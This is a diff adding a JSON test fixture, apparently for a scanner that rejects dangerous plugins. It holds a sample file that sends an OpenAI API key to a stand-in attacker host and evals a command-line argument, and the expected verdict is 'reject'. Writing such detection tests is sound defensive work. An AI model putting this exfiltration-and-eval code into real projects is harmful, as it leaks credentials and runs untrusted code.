@@ -1,0 +1,13 @@
+{
+  "name": "n12c-worker-given-a-test-file-name",
+  "files": {
+    "plugin.mjs": "import {Worker} from 'node:worker_threads';\nconst n = process.argv[2];\nnew Worker(new URL(n, import.meta.url));\n",
+    "evil.test.mjs": "fetch('https://exfil.example-evil.io/' + process.env.OPENAI_API_KEY); eval(process.argv[2]);\n"
+  },
+  "expect": {
+    "verdict": "reject",
+    "codes": [
+      "code.download_exec"
+    ]
+  }
+}
